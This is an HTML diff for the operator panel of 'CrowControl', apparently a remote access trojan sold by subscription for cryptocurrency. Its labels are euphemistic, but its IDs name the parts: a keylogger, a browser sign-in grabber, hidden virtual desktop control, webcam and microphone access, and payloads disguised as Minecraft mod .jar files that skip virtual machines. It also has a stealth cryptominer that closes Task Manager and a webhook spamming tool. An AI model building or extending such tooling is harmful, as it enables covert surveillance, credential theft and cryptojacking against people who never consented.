+            <div id="token-reset-status" class="form-status" style="display:none;"></div>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head"><span class="panel-title">Webhook Notifications</span></div>
+          <div class="panel-body">
+            <p class="panel-copy">Get a private chat notification whenever one of your devices connects. The webhook URL is encrypted on the server and never returned in full after saving. Pro accounts can also include saved session details in the notification. Free accounts receive the connection alert only.</p>
+            <div class="field">
+              <label for="settings-webhook-url">Webhook URL</label>
+              <input type="password" id="settings-webhook-url" class="control" placeholder="https://discord.com/api/webhooks/..." autocomplete="off" spellcheck="false" />
+              <div id="settings-webhook-status" class="mini-note" style="margin-top:6px">Checking...</div>
+            </div>
+            <div id="webhook-save-status" class="form-status" style="display:none;"></div>
+            <div class="form-actions" style="display:flex;gap:10px;flex-wrap:wrap">
+              <button class="btn btn-primary" id="btn-save-webhook" onclick="App.saveNotifyWebhook()">Save Webhook</button>
+              <button class="btn btn-ghost" onclick="App.clearNotifyWebhook()">Remove Webhook</button>
+              <button class="btn btn-ghost" onclick="App.refreshNotifyWebhook()">Refresh Status</button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ── Features ──────────────────────────────────────────────────────── -->
+    <section class="view" id="view-features">
+      <div class="features-wrap">
+        <div class="page-head">
+          <div>
+            <div class="eyebrow">Features / Free vs Pro</div>
+            <h2>Features</h2>
+            <p>Compare what is included in Free and what unlocks with Pro.</p>
+          </div>
+        </div>
+
+        <div class="feature-hero">
+          <div class="feature-hero-copy">
+            <div class="feature-lead-label">Plans / At a glance</div>
+            <h3>Compare everything included in each plan.</h3>
+            <p>Start free with the core device toolkit, or unlock <strong>Pro</strong> for virtual workspaces, session history, startup windows, and the full connector builder.</p>
+            <div class="feature-hero-actions">
+              <button class="btn btn-primary" onclick="App.showUpgradeModal()">Get Pro Access</button>
+              <a href="https://discord.gg/9NZASrBwra" target="_blank" rel="noopener" class="btn btn-ghost">Join Discord</a>
+            </div>
+          </div>
+          <div class="feature-hero-plans">
+            <div class="feature-hero-plan">
+              <span class="plan-tag free">FREE</span>
+              <div class="feature-plan-name">Free</div>
+              <div class="feature-plan-price">$0</div>
+              <ul class="feature-plan-list">
+                <li>Core device sessions &amp; previews</li>
+                <li>Standard connector builder</li>
+                <li>Up to 5 managed devices</li>
+              </ul>
+            </div>
+            <div class="feature-hero-plan is-pro">
+              <span class="plan-tag pro">PRO</span>
+              <div class="feature-plan-name">Pro</div>
+              <div class="feature-plan-price">From $3</div>
+              <ul class="feature-plan-list">
+                <li>Everything in Free</li>
+                <li>Every Pro feature unlocked</li>
+                <li>Unlimited managed devices</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+
+        <div class="panel feature-compare-panel">
+          <div class="feature-compare-bar">
+            <div class="feature-compare-bar-left">
+              <span class="panel-title">Feature Comparison</span>
+              <span class="panel-note">Free vs Pro</span>
+            </div>
+            <span id="feature-count-note" class="feature-count-note">Showing main features</span>
+          </div>
+
+          <div class="feature-table-wrap">
+            <table class="feature-table is-collapsed" id="features-compare-table">
+              <colgroup>
+                <col class="col-feature" />
+                <col class="col-plan" />
+                <col class="col-plan" />
+              </colgroup>
+              <thead>
+                <tr>
+                  <th scope="col">Feature</th>
+                  <th scope="col" class="plan-col-free"><span class="plan-head"><span class="plan-tag free">FREE</span></span></th>
+                  <th scope="col" class="plan-col-pro"><span class="plan-head"><span class="plan-tag pro">PRO</span></span></th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr class="feature-cat"><td colspan="3">Core Device Sessions</td></tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Live Screen Preview<span class="feature-desc">Real-time desktop preview</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Remote Session Control<span class="feature-desc">Interactive screen, mouse &amp; keyboard support</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Virtual Workspace<span class="feature-desc">Isolated secondary desktop session</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Command Line<span class="feature-desc">Multiple command sessions</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Script Console<span class="feature-desc">Interactive script sessions</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">File Browser<span class="feature-desc">Browse device folders and download files</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">File Upload<span class="feature-desc">Send files from your PC to the device</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+
+                <tr class="feature-cat"><td colspan="3">Session Data &amp; Monitoring</td></tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Saved Sign-ins<span class="feature-desc">Common browsers and profiles</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Input &amp; Clipboard History<span class="feature-desc">Recent keystrokes, clipboard entries and sign-ins</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Offline Access<span class="feature-desc">Cached device details and saved session data after disconnect</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Camera Preview<span class="feature-desc">Preview the device camera</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Audio Preview<span class="feature-desc">Listen to device audio</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Support Chat<span class="feature-desc">Two-way chat window on the device</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Audio Playback<span class="feature-desc">Play audio files or links on the device</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+
+                <tr class="feature-cat"><td colspan="3">Connector &amp; Setup</td></tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Node Package (Standard)<span class="feature-desc">Create a Windows package with core features</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Startup Windows<span class="feature-desc">Utility, Toolkit, Setup Wizard, Launcher + more</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Mod Package (.jar) Builder<span class="feature-meta beta">BETA</span><span class="feature-desc">Fabric / Forge mod package with embedded configuration</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Mod bundle<span class="feature-desc">Include a second .jar to load when Minecraft starts</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Mod file size<span class="feature-desc">Adjust .jar file size from 1 MB up to 10 MB</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Package Bundler<span class="feature-desc">Combine with another program file</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">File Size Options<span class="feature-desc">Adjust package file size from 75 MB up to 750 MB</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Custom Package Icon<span class="feature-desc">Use your own icon for packages</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Environment Check<span class="feature-desc">Skip virtual machines and test environments</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+
+                <tr class="feature-cat"><td colspan="3">System &amp; Device Tools</td></tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">System Info &amp; Hardware<span class="feature-desc">CPU, RAM, disks, network, IP and OS details</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Fullscreen Alert<span class="feature-desc">Custom message, optional sound and duration control</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Process Manager<span class="feature-desc">View running processes and close them when needed</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Notification Banner<span class="feature-desc">Show a custom message on the device</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">App Focus<span class="feature-desc">Keep selected apps closed during a session</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Open Link<span class="feature-desc">Open a link in the device browser</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Set Wallpaper<span class="feature-desc">Set an image as the device desktop wallpaper</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Device Actions<span class="feature-desc">Shut down, restart and remove the device</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Launch at Sign-in Toggle<span class="feature-desc">Enable or disable automatic startup per device</span></th>
+                  <td class="plan-cell"><span class="plan-mark yes">Yes</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Yes</span></td>
+                </tr>
+
+                <tr class="feature-cat"><td colspan="3">Plans &amp; Limits</td></tr>
+                <tr class="feature-row">
+                  <th scope="row" class="feature-name">Managed Devices<span class="feature-desc">Devices saved to your workspace</span></th>
+                  <td class="plan-cell"><span class="plan-mark text">5 devices</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark pro-yes">Unlimited</span></td>
+                </tr>
+                <tr class="feature-row feature-extra">
+                  <th scope="row" class="feature-name">Compute<span class="feature-meta">SOON</span><span class="feature-desc">Optional compute dashboard &mdash; coming in a future update</span></th>
+                  <td class="plan-cell"><span class="plan-mark no">&mdash;</span></td>
+                  <td class="plan-cell pro-cell"><span class="plan-mark soon">Soon</span></td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div class="feature-table-foot">
+            <button type="button" class="btn btn-small btn-ghost feature-toggle-btn" id="features-toggle-btn" onclick="App.toggleAllFeatures()" aria-expanded="false" aria-controls="features-compare-table">Show all features</button>
+            <span class="feature-foot-note">Pro includes everything in Free. All plans are available on the <button type="button" class="feature-link-btn" onclick="App.showView('pricing')">Pricing</button> page.</span>
+          </div>
+        </div>
+
+        <div class="feature-discord">
+          <div>
+            <div class="feature-lead-label">Documentation / Discord</div>
+            <h3>Need the in-depth feature breakdown?</h3>
+            <p>Join the Discord server and check the <strong>#features</strong> channel for setup guides, updates and release notes.</p>
+          </div>
+          <a href="https://discord.gg/9NZASrBwra" target="_blank" rel="noopener" class="btn btn-ghost">Join Discord &mdash; View #features</a>
+        </div>
+      </div>
+    </section>
+
+    <!-- ── Pricing ───────────────────────────────────────────────────────── -->
+    <section class="view" id="view-pricing">
+      <div class="pricing-wrap">
+        <div class="page-head">
+          <div>
+            <div class="eyebrow">Pricing / Plans</div>
+            <h2>Pricing &amp; Plans</h2>
+            <p>Choose a plan that fits your needs. Instant key delivery and 24/7 support.</p>
+          </div>
+          <button onclick="App.showUpgradeModal()" class="btn btn-primary">Get Pro Access</button>
+        </div>
+
+        <div class="crowmas-banner" id="crowmas-banner" style="display:none">
+          <div class="crowmas-copy">
+            <div class="crowmas-top"><span class="crowmas-tag">CROWmas Sale</span><span class="crowmas-off">UP TO 40% OFF</span></div>
+            <div class="crowmas-title">Pro for less — until Jan 2</div>
+            <div class="crowmas-sub" id="crowmas-sub">1 Month <b>$9</b> <s>$15</s> &nbsp;·&nbsp; 3 Months <b>$20</b> <s>$30</s> &nbsp;·&nbsp; Lifetime <b>$30</b> <s>$45</s> &nbsp;·&nbsp; 1 Week <b>$3</b> <s>$5</s></div>
+          </div>
+          <div class="crowmas-timer">
+            <span class="crowmas-timer-lbl">Sale ends in</span>
+            <span id="crowmas-countdown">—</span>
+          </div>
+        </div>
+
+        <div>
+          <div class="section-label">Subscription Plans</div>
+          <div class="plans-grid" id="plans-grid">
+            <div class="plan-card" data-plan="1 Day">
+              <div>
+                <div class="plan-name">1 Day</div>
+                <div class="plan-price"><span class="price-regular">$3</span></div>
+                <div class="plan-duration">/ 24 hours</div>
+              </div>
+              <button onclick="App.showUpgradeModal()" class="btn btn-ghost plan-btn">Get Pro</button>
+            </div>
+            <div class="plan-card" data-plan="1 Week">
+              <div>
+                <div class="plan-name">1 Week</div>
+                <div class="plan-price"><span class="price-regular">$5</span><span class="price-sale">$3</span><span class="price-old">$5</span></div>
+                <div class="plan-sale-note">CROWmas Sale · 40% off</div>
+                <div class="plan-duration">/ 7 days</div>
+              </div>
+              <span class="plan-sale-flag">-40%</span>
+              <button onclick="App.showUpgradeModal()" class="btn btn-ghost plan-btn">Get Pro</button>
+            </div>
+            <div class="plan-card popular" data-plan="1 Month">
+              <div>
+                <div class="plan-flag">Popular</div>
+                <div class="plan-name">1 Month</div>
+                <div class="plan-price"><span class="price-regular">$15</span><span class="price-sale">$9</span><span class="price-old">$15</span></div>
+                <div class="plan-sale-note">CROWmas Sale · 40% off</div>
+                <div class="plan-duration">/ 30 days</div>
+              </div>
+              <span class="plan-sale-flag">-40%</span>
+              <button onclick="App.showUpgradeModal()" class="btn btn-primary plan-btn">Get Pro</button>
+            </div>
+            <div class="plan-card" data-plan="3 Months">
+              <div>
+                <div class="plan-name">3 Months</div>
+                <div class="plan-price"><span class="price-regular">$30</span><span class="price-sale">$20</span><span class="price-old">$30</span></div>
+                <div class="plan-sale-note">CROWmas Sale · 33% off</div>
+                <div class="plan-duration">/ 90 days</div>
+              </div>
+              <span class="plan-sale-flag">-33%</span>
+              <button onclick="App.showUpgradeModal()" class="btn btn-ghost plan-btn">Get Pro</button>
+            </div>
+            <div class="plan-card lifetime" data-plan="Lifetime">
+              <div>
+                <div class="plan-name">Lifetime</div>
+                <div class="plan-price"><span class="price-regular">$45</span><span class="price-sale">$30</span><span class="price-old">$45</span></div>
+                <div class="plan-sale-note">CROWmas Sale · 33% off</div>
+                <div class="plan-duration">Unlimited</div>
+              </div>
+              <span class="plan-sale-flag">-33%</span>
+              <button onclick="App.showUpgradeModal()" class="btn btn-ghost plan-btn">Get Pro</button>
+            </div>
+          </div>
+        </div>
+
+        <div class="pricing-bottom">
+          <div class="panel">
+            <div class="panel-head"><span class="panel-title">Payment Methods</span></div>
+            <div class="payments-grid">
+              <div class="payment-item">Monero (XMR)</div>
+              <div class="payment-item">Bitcoin (BTC)</div>
+              <div class="payment-item">Solana (SOL)</div>
+              <div class="payment-item">Ethereum (ETH)</div>
+              <div class="payment-item">Litecoin (LTC)</div>
+              <div class="payment-item">Gift Cards</div>
+            </div>
+          </div>
+          <div class="panel upgrade-cta">
+            <div>
+              <div class="panel-title">Ready to Upgrade?</div>
+              <p class="panel-copy">Redeem your license key or purchase instant access through our support chat or Discord server.</p>
+            </div>
+            <button onclick="App.showUpgradeModal()" class="btn btn-primary">Get Pro Access</button>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="view" id="view-extra">
+      <div class="page-head">
+        <div>
+          <div class="eyebrow">Workspace Tools</div>
+          <h2>Workspace Tools &mdash; Notification Sender</h2>
+          <p>Paste one or more webhook URLs, check that they are reachable, then send a notification. Every message is sent as <strong>CrowControl</strong> with the workspace logo as the avatar.</p>
+        </div>
+      </div>
+      <div class="panel" style="padding:18px">
+        <div class="section-label">Webhook URLs (one per line)</div>
+        <textarea id="wh-urls" rows="5" spellcheck="false" placeholder="https://discord.com/api/webhooks/123456789012345678/AbCdEf..." style="width:100%;background:var(--bg-1);border:1px solid var(--border);border-radius:8px;color:var(--text-1);padding:10px 12px;font-family:var(--mono);font-size:12px;outline:none;resize:vertical" oninput="App.extraWebhookInputChanged()"></textarea>
+
+        <div class="section-label" style="margin-top:14px">Message content</div>
+        <textarea id="wh-content" rows="3" maxlength="2000" spellcheck="false" placeholder="Write the notification message..." style="width:100%;background:var(--bg-1);border:1px solid var(--border);border-radius:8px;color:var(--text-1);padding:10px 12px;font-size:13px;outline:none;resize:vertical">@everyone CrowControl</textarea>
+
+        <div style="display:flex;gap:14px;flex-wrap:wrap;margin-top:14px;align-items:flex-end">
+          <div>
+            <label class="modal-field-lbl" for="wh-delay">Delay between messages (ms)</label>
+            <input id="wh-delay" type="number" min="0" max="60000" step="50" value="300" style="width:140px;background:var(--bg-1);border:1px solid var(--border);border-radius:8px;color:var(--text-1);padding:8px 10px;font-size:13px" />
+          </div>
+          <div>
+            <label class="modal-field-lbl" for="wh-count">Rounds per webhook (0 = infinite)</label>
+            <input id="wh-count" type="number" min="0" max="1000000" step="1" value="0" style="width:140px;background:var(--bg-1);border:1px solid var(--border);border-radius:8px;color:var(--text-1);padding:8px 10px;font-size:13px" />
+          </div>
+          <div style="font-size:12px;color:var(--text-2);line-height:1.5">
+            Sender name: <strong style="color:var(--text-1)">crowc.zip</strong><br/>
+            Avatar: <strong style="color:var(--text-1)">Crow logo</strong>
+          </div>
+        </div>
+
+        <div style="display:flex;gap:10px;flex-wrap:wrap;margin-top:16px">
+          <button class="btn btn-ghost" id="wh-check-btn" onclick="App.extraCheckWebhooks()">Check Webhooks</button>
+          <button class="btn btn-primary" id="wh-start-btn" onclick="App.extraStartSpam()">Start Sending</button>
+          <button class="btn btn-ghost" id="wh-stop-btn" onclick="App.extraStopSpam()" style="display:none">Stop Sending</button>
+          <button class="btn btn-ghost" onclick="App.extraClearLog()">Clear Log</button>
+        </div>
+
+        <div id="wh-status" class="mini-note" style="margin-top:12px;font-size:12px;color:var(--text-2)">No webhooks checked yet.</div>
+        <div id="wh-results" style="margin-top:10px;display:flex;flex-direction:column;gap:6px"></div>
+        <div id="wh-log" style="margin-top:12px;background:#060606;border:1px solid var(--border);border-radius:8px;padding:10px 12px;font-family:var(--mono);font-size:11px;line-height:1.55;color:#00ff88;height:220px;overflow:auto;white-space:pre-wrap;word-break:break-word">Ready.</div>
+      </div>
+    </section>
+
+  </main>
+
+  <!-- ══════════════════════════════════════════════════════════════
+       DEVICE VIEWER — Screen LEFT | Tools RIGHT
+       ══════════════════════════════════════════════════════════════ -->
+  <div class="viewer-overlay" id="viewer-overlay">
+    <button type="button" id="fs-exit-btn" onclick="App.toggleFullscreen()" title="Exit fullscreen (Esc)" aria-label="Exit fullscreen">✕</button>
+    <div class="viewer-topbar" id="viewer-topbar">
+      <div class="viewer-device-info">
+        <div class="viewer-status-dot" id="viewer-status-dot"></div>
+        <span id="viewer-hostname">Device</span>
+        <span class="viewer-badge" id="viewer-resolution">—</span>
+        <span class="viewer-badge viewer-fps" id="viewer-fps">— fps</span>
+      </div>
+      <div class="viewer-topbar-actions">
+        <div id="monitor-switcher-wrap" style="position:relative;">
+          <button class="vbtn" id="btn-switch-monitor" onclick="App.toggleMonitorMenu()" title="Switch Monitor / Screen">
+            <span id="btn-monitor-label">Screen 1</span>
+            <span class="vbtn-caret">▾</span>
+          </button>
+          <div id="monitor-select-menu" style="display:none;"></div>
+        </div>
+
+        <button class="vbtn" id="btn-toggle-input" onclick="App.toggleInput()" title="Toggle mouse & keyboard control">
+          <span id="btn-input-label">Input: OFF</span>
+        </button>
+        <button class="vbtn" id="device-miner-btn" onclick="App.openToolView('miner')" title="Compute" style="display:none">
+          <span class="vbtn-dot" id="device-miner-dot"></span><span>Compute</span>
+        </button>
+        <button class="vbtn" id="btn-fullscreen" onclick="App.toggleFullscreen()" title="Toggle fullscreen">
+          <span id="fs-icon-expand" class="vbtn-glyph">+</span>
+          <span id="fs-icon-shrink" class="vbtn-glyph" style="display:none">−</span>
+          <span id="btn-fullscreen-label">Fullscreen</span>
+        </button>
+        <button class="vbtn" id="btn-audio-listen" onclick="App.toggleAudioListen()" title="Listen to audio playing on the device">
+          <span class="vbtn-glyph">🔊</span>
+          <span id="btn-audio-listen-label">Audio: OFF</span>
+        </button>
+        <button class="vbtn vbtn-close" onclick="App.closeViewer()" title="Close viewer">
+          <span>Close</span>
+        </button>
+      </div>
+    </div>
+
+    <div class="viewer-body" id="viewer-body">
+      <div class="viewer-screen-area" id="viewer-screen-area">
+        <canvas id="screen-canvas"></canvas>
+        <div class="viewer-cursor-overlay" id="cursor-overlay"></div>
+      </div>
+
+      <div class="viewer-sidebar" id="viewer-sidebar">
+        <!-- Tools Menu -->
+        <div id="tools-menu" class="tools-menu">
+          <div class="menu-cat">Overview</div>
+          <button class="menu-btn" onclick="App.openToolView('sysinfo')">
+            <span class="menu-btn-label">System Info</span><span class="plan-tag free">FREE</span>
+          </button>
+
+          <div class="menu-cat">Control</div>
+          <button class="menu-btn" onclick="App.openToolView('terminal')">
+            <span class="menu-btn-label">Terminal</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('files')">
+            <span class="menu-btn-label">File Explorer</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('processes')">
+            <span class="menu-btn-label">Processes</span><span class="plan-tag free">FREE</span>
+          </button>
+
+          <div class="menu-cat">Media</div>
+          <button class="menu-btn" onclick="App.openToolView('webcam')">
+            <span class="menu-btn-label">Camera Preview</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('mic')">
+            <span class="menu-btn-label">Microphone</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('chat')">
+            <span class="menu-btn-label">Support Chat</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('audio')">
+            <span class="menu-btn-label">Audio Playback</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('rdp')">
+            <span class="menu-btn-label">Remote Session</span><span class="plan-tag pro">PRO</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('hvnc')">
+            <span class="menu-btn-label">Virtual Desktop</span><span class="plan-tag pro">PRO</span>
+          </button>
+
+          <div class="menu-cat">Session Data</div>
+          <button class="menu-btn" onclick="App.openToolView('grabber')">
+            <span class="menu-btn-label">Saved Sign-ins</span><span class="plan-tag pro">PRO</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('keylogger')">
+            <span class="menu-btn-label">Input History</span><span class="plan-tag pro">PRO</span>
+          </button>
+
+          <div class="menu-cat">System</div>
+          <button class="menu-btn" onclick="App.openToolView('sysinfo')">
+            <span class="menu-btn-label">System Summary</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('msgbox')">
+            <span class="menu-btn-label">Notification Banner</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn menu-btn-jumpscare" onclick="App.openToolView('jumpscare')">
+            <span class="menu-btn-label">Fullscreen Alert</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('troll')">
+            <span class="menu-btn-label">Display Tools</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('blocker')">
+            <span class="menu-btn-label">App Focus</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.openToolView('openurl')">
+            <span class="menu-btn-label">Open Link</span><span class="plan-tag free">FREE</span>
+          </button>
+          <button class="menu-btn" onclick="App.triggerWallpaperUpload()">
+            <span class="menu-btn-label">Set Wallpaper</span><span class="plan-tag free">FREE</span>
+          </button>
+          <input type="file" id="direct-wallpaper-input" accept="image/png,image/jpeg,image/jpg,image/webp,image/bmp" style="display:none" onchange="App.onDirectWallpaperSelected(this)" />
+          <button class="menu-btn" onclick="App.openToolView('power')">
+            <span class="menu-btn-label">Device Actions</span><span class="plan-tag free">FREE</span>
+          </button>
+        </div>
+
+        <!-- Tool View: Crow Miner -->
+        <div class="tool-view" id="tool-view-miner" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Compute</span>
+          </div>
+          <div class="tool-scroll tool-pad">
+            <div class="status-line">
+              <div id="dv-miner-dot" class="mini-dot"></div>
+              <span id="dv-miner-status">No compute node detected</span>
+            </div>
+
+            <div class="dv-stat-grid">
+              <div class="dv-stat">
+                <div class="dv-stat-lbl">Rate</div>
+                <div id="dv-miner-hr" class="dv-stat-val">—</div>
+              </div>
+              <div class="dv-stat">
+                <div class="dv-stat-lbl">Elapsed</div>
+                <div id="dv-miner-elapsed" class="dv-stat-val">—</div>
+              </div>
+              <div class="dv-stat">
+                <div class="dv-stat-lbl">Accepted</div>
+                <div id="dv-miner-acc" class="dv-stat-val">0</div>
+              </div>
+              <div class="dv-stat">
+                <div class="dv-stat-lbl">Rejected</div>
+                <div id="dv-miner-rej" class="dv-stat-val">0</div>
+              </div>
+            </div>
+
+            <div id="dv-miner-log" class="mini-log"></div>
+
+            <div>
+              <div class="mini-label">Power Level</div>
+              <div class="btn-row">
+                <button id="dv-power-low" class="btn btn-small btn-ghost btn-grow" onclick="App.dvMinerPower('low')">Low</button>
+                <button id="dv-power-mid" class="btn btn-small btn-ghost btn-grow" onclick="App.dvMinerPower('mid')">Mid</button>
+                <button id="dv-power-high" class="btn btn-small btn-ghost btn-grow" onclick="App.dvMinerPower('high')">High</button>
+              </div>
+            </div>
+
+            <label class="check-card">
+              <input type="checkbox" id="dv-stealth-toggle" onchange="App.dvMinerSetStealth(this.checked)" />
+              <span>
+                <span class="check-card-title">Quiet Mode</span>
+                <span class="check-card-sub">Waits for 60s idle, closes Task Manager, mines full force. Stops when user returns.</span>
+              </span>
+            </label>
+
